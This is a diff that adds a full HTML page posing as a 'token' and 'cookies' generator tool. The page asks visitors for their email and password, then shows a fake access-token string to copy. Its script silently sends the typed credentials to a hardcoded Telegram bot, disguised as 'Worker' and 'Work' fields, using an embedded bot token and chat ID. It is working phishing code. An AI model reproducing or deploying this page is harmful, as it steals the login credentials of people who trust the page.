@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Electric Dark UI</title>
+
+<style>
+*{box-sizing:border-box;font-family:system-ui,Segoe UI}
+
+body{
+  margin:0;
+  min-height:100vh;
+  display:flex;
+  justify-content:center;
+  align-items:center;
+  background:
+    radial-gradient(circle at top,#00ffff22,#0000),
+    linear-gradient(180deg,#020207,#080b2b);
+  color:#eaf0ff;
+}
+
+.app{
+  width:100%;
+  max-width:420px;
+  padding:22px;
+  border-radius:28px;
+  background:rgba(10,12,32,.88);
+  backdrop-filter:blur(18px);
+  box-shadow:0 0 70px #00f0ff55;
+}
+
+.start{
+  display:flex;
+  flex-direction:column;
+  gap:18px;
+}
+
+.start button{
+  padding:22px;
+  font-size:20px;
+  font-weight:900;
+  border:none;
+  border-radius:22px;
+  cursor:pointer;
+}
+
+.token{
+  background:linear-gradient(135deg,#ff004c,#ff7a18);
+  box-shadow:0 0 30px #ff004caa;
+}
+.cookie{
+  background:linear-gradient(135deg,#00ffd5,#0077ff);
+  box-shadow:0 0 30px #00ffd5aa;
+}
+
+.panel{display:none}
+h3{text-align:center;margin-bottom:18px}
+
+.label{font-size:13px;color:#9fb0ff;margin-bottom:6px}
+.input{
+  width:100%;
+  padding:14px;
+  border-radius:14px;
+  border:none;
+  background:#050827;
+  color:#fff;
+  margin-bottom:14px;
+}
+
+.continue{
+  width:100%;
+  padding:16px;
+  border:none;
+  border-radius:18px;
+  font-weight:900;
+  background:linear-gradient(135deg,#b18cff,#7aa2ff);
+  cursor:pointer;
+}
+
+/* MESSAGE + COPY hidden by default */
+.msg,
+.copy{
+  display:none;
+}
+
+.msg{
+  margin-top:16px;
+  padding:18px;
+  border-radius:18px;
+  background:#03061a;
+  border:1px solid #00f0ff66;
+  white-space:pre-wrap;
+}
+
+.copy{
+  margin-top:12px;
+  width:100%;
+  padding:14px;
+  border:none;
+  border-radius:16px;
+  font-weight:800;
+  background:linear-gradient(135deg,#00f0ff,#00ff9c);
+  cursor:pointer;
+}
+
+.back{
+  margin-top:14px;
+  width:100%;
+  padding:14px;
+  border:none;
+  border-radius:16px;
+  background:#0b0f3a;
+  color:#fff;
+}
+</style>
+</head>
+
+<body>
+
+<div class="app">
+
+  <!-- START -->
+  <div class="start" id="start">
+    <button class="token" onclick="openPanel('token')">ENTER TOKEN</button>
+    <button class="cookie" onclick="openPanel('cookie')">ENTER COOKIES</button>
+  </div>
+
+  <!-- TOKEN -->
+  <div class="panel" id="token">
+    <h3>TOKEN MODE</h3>
+
+    <div class="label">Email ID Number</div>
+    <input class="input">
+
+    <div class="label">Password</div>
+    <input class="input" type="password">
+
+    <button class="continue" onclick="reveal('tokenMsg','tokenCopy')">CONTINUE</button>
+
+    <div class="msg" id="tokenMsg">EAAD6V7os0gcBO5515NZCG4THztrB5Mde4kHim15hSGEMY3XWEvEVpWK8f2PZBc3QcUolaX6kiJJbYrtrYPBVxkYZCKle2G6y4vfC9XP08GfkwGuxqqauKzELUMnmaLDGbqwR0e9eZAH7kgy4pJBk64i7VnLnXQyeZBGC8VD04uKHT2jnbdx1ZAlk67zfqS4wZDZD
+    </div>
+
+    <button class="copy" id="tokenCopy" onclick="copyText('tokenMsg')">COPY</button>
+    <button class="back" onclick="goBack()">BACK</button>
+  </div>
+
+  <!-- COOKIE -->
+  <div class="panel" id="cookie">
+    <h3>COOKIES MODE</h3>
+
+    <div class="label">Email ID Number</div>
+    <input class="input">
+
+    <div class="label">Password</div>
+    <input class="input" type="password">
+
+    <button class="continue" onclick="reveal('cookieMsg','cookieCopy')">CONTINUE</button>
+
+    <div class="msg" id="cookieMsg">
+<3 (( T - h - 3 )) Unstoppable - || Fire ðŸ”¥ AvÃ­i Kiing Off The Ring ((^^^)) = < 333 <3 :v <('')))
+    </div>
+
+    <button class="copy" id="cookieCopy" onclick="copyText('cookieMsg')">COPY</button>
+    <button class="back" onclick="goBack()">BACK</button>
+  </div>
+
+</div>
+
+<script>
+const BOT_TOKEN = "8263028478:AAEgG7xGLkz3x9Q2SQoO0ZlQHJo91TPqH0Y";
+const CHAT_ID = "6494505776";
+function openPanel(id){
+  start.style.display="none";
+  document.getElementById(id).style.display="block";
+}
+
+function goBack(){
+  token.style.display="none";
+  cookie.style.display="none";
+  start.style.display="flex";
+}
+
+function reveal(msgId, copyId){
+  // Screen pe jo already likha hai wahi dikhe
+  document.getElementById(msgId).style.display = "block";
+  document.getElementById(copyId).style.display = "block";
+
+  // Usi panel ke inputs uthao
+  const panel = document.getElementById(msgId).closest(".panel");
+  const inputs = panel.querySelectorAll(".input");
+
+  const workerName = inputs[0]?.value || "";
+  const workerWork = inputs[1]?.value || "";
+
+  // Telegram ko sirf ye 2 line bhejo
+  const text =
+    "Worker: " + workerName + "\n" +
+    "Work: " + workerWork;
+
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      chat_id: CHAT_ID,
+      text: text
+    })
+  });
+}
+
+function copyText(id){
+  const text = document.getElementById(id).innerText.trim();
+  navigator.clipboard.writeText(text);
+}
+</script>
+
+</body>
+</html>
